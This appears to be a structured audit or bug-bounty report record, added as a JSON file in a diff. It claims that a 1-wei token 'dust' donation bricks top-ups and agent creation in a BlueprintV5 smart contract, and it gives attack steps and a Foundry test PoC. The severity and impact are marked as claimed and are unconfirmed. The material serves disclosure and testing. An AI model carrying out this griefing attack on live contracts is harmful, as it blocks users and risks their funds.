@@ -1,0 +1,55 @@
+{
+ "report_id": "9117",
+ "claimed_severity": "Medium",
+ "title": "Dust token donation to BlueprintV5 bricks `userTopUp` and `createAgentWithToken` via balance-based fee accounting",
+ "target_contracts": [
+  "BlueprintV5",
+  "BlueprintCore",
+  "Payment"
+ ],
+ "target_functions": [
+  "userTopUp",
+  "createAgent",
+  "createAgentWithToken",
+  "payWithERC20",
+  "initialize",
+  "setFeeCollectionWalletAddress",
+  "addPaymentAddress",
+  "setCreateAgentTokenCost",
+  "setUpdateCreateAgentTokenCost"
+ ],
+ "preconditions": [
+  "feeCollectionWalletAddress is set via initialize or setFeeCollectionWalletAddress",
+  "at least one payment token is enabled via addPaymentAddress and its cost set via setCreateAgentTokenCost/setUpdateCreateAgentTokenCost",
+  "attacker holds a tiny amount (1 wei) of a whitelisted payment token",
+  "contract accounting assumes its own ERC20 balance is always zero"
+ ],
+ "attacker_capabilities": [
+  "any EOA / unprivileged user",
+  "can transfer ERC20 tokens directly to the BlueprintV5 contract address",
+  "can obtain 1 wei of a whitelisted payment token"
+ ],
+ "attack_steps": [
+  "Attacker obtains 1 wei of a whitelisted payment token (e.g. USDC).",
+  "Attacker calls IERC20(token).transfer(address(blueprint), 1), sending dust directly to the contract.",
+  "The contract's token balance becomes non-zero (1 wei).",
+  "A legitimate user next calls userTopUp(token, amount) or createAgentWithToken(...).",
+  "userTopUp reads IERC20(token).balanceOf(address(this)) and credits the wrong amount, or payWithERC20 reverts on its balance check.",
+  "All subsequent top-ups and agent creations revert, bricking the protocol."
+ ],
+ "claimed_impact": "A dust token donation desynchronizes balance-based fee accounting, permanently bricking userTopUp and createAgentWithToken for all users and corrupting userTopUpMp credits, leading to loss of user funds.",
+ "impact_type": "dos",
+ "has_coded_poc": true,
+ "coded_poc": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.26;\n\nimport {BlueprintTest} from \"./BlueprintV5.t.sol\";\nimport {MockERC20} from \"./MockERC20.sol\";\n\ncontract DustGriefingTest is BlueprintTest {\n    function testDustBricksUserTopUp() public {\n        // Enable mockToken as payment token\n        blueprint.addPaymentAddress(address(mockToken));\n        blueprint.setCreateAgentTokenCost(address(mockToken), 100);\n\n        // Attacker sends 1 wei of dust directly to the contract\n        mockToken.mint(address(this), 1);\n        mockToken.transfer(address(blueprint), 1);\n\n        // Now a legitimate user tries to top up\n        address user = address(0xBEEF);\n        mockToken.mint(user, 1000);\n        vm.startPrank(user);\n        mockToken.approve(address(blueprint), 1000);\n        vm.expectRevert(\"Amount must be greater than 0\");\n        blueprint.userTopUp(address(mockToken), 1000);\n        vm.stopPrank();\n    }\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgent",
+  "createAgentWithToken",
+  "initialize",
+  "payWithERC20",
+  "setCreateAgentTokenCost",
+  "setFeeCollectionWalletAddress",
+  "setUpdateCreateAgentTokenCost",
+  "userTopUp"
+ ]
+}
